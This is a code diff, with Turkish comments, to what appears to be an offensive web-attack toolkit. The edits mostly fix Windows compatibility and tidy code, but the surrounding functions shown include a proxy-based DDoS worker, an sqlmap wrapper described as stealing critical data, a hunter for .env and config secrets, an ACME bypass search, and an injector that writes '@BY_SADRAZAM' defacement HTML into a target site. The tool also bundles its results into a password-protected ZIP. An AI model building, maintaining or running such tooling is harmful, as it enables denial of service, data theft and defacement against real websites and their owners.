@@ -32,16 +32,24 @@ import shutil as _shutil
 def _bul_nmap_kismi():
     """nmap binary'sini paket içinde veya sistemde bul."""
     _base = os.path.dirname(os.path.abspath(__file__))
-    adaylar = [
-        os.path.join(_base, "nmap_kismi", "bin", "nmap"),          # Aynı dizin (eski)
-        os.path.join(_base, "..", "nmap_kismi", "bin", "nmap"),    # Bir üst dizin (zip çıkarma)
-        os.path.join(_base, "..", "nmap_kismi", "nmap_kismi", "bin", "nmap"),  # Çift katman
-    ]
+    # V2.100.0: Windows'ta nmap.exe — aday listesi platforma göre kurulur
+    adlar = ["nmap.exe", "nmap"] if os.name == "nt" else ["nmap"]
+    adaylar = []
+    for ad in adlar:
+        adaylar += [
+            os.path.join(_base, "nmap_kismi", "bin", ad),          # Aynı dizin (eski)
+            os.path.join(_base, "..", "nmap_kismi", "bin", ad),    # Bir üst dizin (zip çıkarma)
+            os.path.join(_base, "..", "nmap_kismi", "nmap_kismi", "bin", ad),  # Çift katman
+        ]
     for a in adaylar:
         p = os.path.normpath(a)
         if os.path.exists(p):
             return p
-    return _shutil.which("nmap") or "nmap"
+    for ad in adlar:
+        bulunan = _shutil.which(ad)
+        if bulunan:
+            return bulunan
+    return "nmap"
 
 _NMAP_KISMI = _bul_nmap_kismi()
 NMAP = _NMAP_KISMI
@@ -89,7 +97,6 @@ def _ddos_worker(url, port, stop_event, proxy, istatistik):
     """DDOS worker thread — proxy ile istek atar.
     BUG-C1 FIX: sure=0 (immutable int) yerine threading.Event ile durdurma.
     BUG-S1 FIX: 'import requests' tekrarı kaldırıldı (üstte zaten var)."""
-    baslangic = time.time()
     while not stop_event.is_set():
         try:
             hedef = f"{url}:{port}"
@@ -312,6 +319,11 @@ def _nmap_vuln_ozet(nmap_cikti):
     return list(dict.fromkeys(vulnlar))[:20]  # deduplicate, max 20
 
 def asama2_zafiyet_tarama(parsed, out_dir, seviye, durum=None):
+    """Zafiyet tarama. Dönüş: {araç_adı: çıktı} sözlüğü.
+
+    V2.100.0-FIX: Boş durumda {} dönüyordu; çağıran taraf len() alınca
+    sözlük sayısı (0) yerine doğru sonuç gelir. Sözleşme artık sabit.
+    """
     cfg = CFG.LEVELS[seviye]
     if not cfg["zafiyet_tarama"]:
         return {}
@@ -358,7 +370,7 @@ def _sqlmap(url, out_dir, etiket, level, risk, threads,
     """V1.600.0: GÜÇLENDİRİLMİŞ SQLi — tam_veri=True ise daha gizli/kritik veri çalar."""
     if not os.path.exists(SQLMAP):
         return 1, "sqlmap bulunamadı", {}
-    cmd = ["python3", SQLMAP, "-u", url, "--batch",
+    cmd = [CFG.PYTHON_CMD, SQLMAP, "-u", url, "--batch",
            f"--level={level}", f"--risk={risk}",
            f"--threads={min(threads, CFG.SQLMAP_THREADS_MAX)}",
            f"--timeout={CFG.SQLMAP_TIMEOUT}",
@@ -445,7 +457,7 @@ def _arac_kurulu_mu(arac):
             "dirsearch": DIRSEARCH, "xsstrike": XSSTRIKE,
         }
         komut = degiskenler.get(ad, komut)
-    if komut.startswith("python3") or komut.startswith("java"):
+    if komut.startswith(CFG.PYTHON_CMD) or komut.startswith("python3") or komut.startswith("java"):
         for k in arac["komut"]:
             if "{" in k:
                 ad2 = arac["ad"]
@@ -900,11 +912,16 @@ def _env_ve_config_avla(htt, base, kod_dir, indirilen):
     return bulunan_sirlar
 
 
-def _benzersiz_dosya_adi(fp):
-    n, ext = os.path.splitext(fp)
+def _benzersiz_dosya_adi(fp, max_ad=180):
+    # V2.100.0-FIX: Windows'ta ad >255 karakter olursa WinError 206. Kök kırpılır.
+    dizin, ad = os.path.split(fp)
+    n, ext = os.path.splitext(ad)
+    if len(n) > max_ad:
+        n = n[:max_ad]
+    fp = os.path.join(dizin, n + ext)
     i = 1
     while os.path.exists(fp):
-        fp = f"{n}_{i}{ext}"; i += 1
+        fp = os.path.join(dizin, f"{n}_{i}{ext}"); i += 1
     return fp
 
 
@@ -1096,7 +1113,6 @@ def kaynak_kod_av(parsed, out_dir, seviye, hedef_listesi=None):
       5) Spider + statik asset indirme (JS/CSS içi gizli veri taraması dahil)
     Tüm bulgular kod_dir altına yazılır, sır raporu ayrı tutulur.
     """
-    cfg = CFG.LEVELS[seviye]
     base = f"{parsed.scheme}://{parsed.netloc}"
     host = parsed.netloc.split(":")[0]
     kod_dir = os.path.join(out_dir, "kaynak_kod")
@@ -1345,7 +1361,7 @@ def _acme_bypass_ara(htt, base, kod_dir, indirilen):
             bulgular.append(path)
             core.log(f"      ACME BULGU: {path} ({len(r.content)}B)", core.G)
             
-        except Exception as e:
+        except Exception:
             continue
     
     # ACME bypass raporu
@@ -1371,7 +1387,7 @@ def _acme_bypass_ara(htt, base, kod_dir, indirilen):
     return bulgular
 
 # ═══════════════════════ V122: KAYNAK KOD ENJEKSİYONU ════════════════════
-def kaynak_kod_enjeksiyonu(parsed, out_dir, seviye, kaynak_kod_dir):
+def kaynak_kod_enjeksiyonu(parsed, out_dir, seviye, _kaynak_kod_dir=None):
     """V122 YENİ: Sitenin kaynak koduna @BY_SADRAZAM dalgalı HTML enjekte et.
     - Siteye index.html dosyası yazılır (eğer yazılabilirse)
     - @BY_SADRAZAM dalgalı animasyonlu HTML eklenir
@@ -1385,7 +1401,6 @@ def kaynak_kod_enjeksiyonu(parsed, out_dir, seviye, kaynak_kod_dir):
     core.line()
     core.log("V122: KAYNAK KOD ENJEKSİYONU — @BY_SADRAZAM dalgalı HTML", core.KAN_B)
 
-    host = parsed.netloc.split(":")[0]
     base = f"{parsed.scheme}://{parsed.netloc}"
     htt = core.Htt(base)
 
@@ -1574,7 +1589,6 @@ def operasyon(parsed, out_dir, seviye, sifre=None, durum=None):
             else:
                 _log("KOD", f"Tur {tur}: kaynak kod avı başlatılıyor ({'yeni zafiyet' if zafiyet_yeni else 'ilk tarama'}) ...")
             _kaynak_onbellegi = kaynak_kod_av(parsed, out_dir, seviye)
-            _kaynak_son_tur = tur
             _kaynak_onceki_zafiyet = zafiyet
             if _tam_kaynak_zaman:
                 _tam_kaynak_son_tur = tur
@@ -1704,7 +1718,8 @@ def operasyon(parsed, out_dir, seviye, sifre=None, durum=None):
         _asama("sifre", "tamamlandi")
 
     # ── ZIP ─────────────────────────────────────────────────────────
-    domain_safe = re.sub(r"[^A-Za-z0-9._-]", "_", parsed.netloc)
+    # V2.100.0-FIX: netloc port içerebilir (`:` Windows'ta yasak) — temizle
+    domain_safe = re.sub(r'[<>:"/\\|?*\x00-\x1f]', "_", parsed.netloc).strip(" .")[:80] or "hedef"
     stamp = time.strftime("%Y%m%d_%H%M%S")
     zip_yolu = os.path.join(core.get_storage_dir(), f"SQL_VEYAT_{domain_safe}_{stamp}.zip")
     sifre_ = sifre if cfg["sifreli_zip"] else None
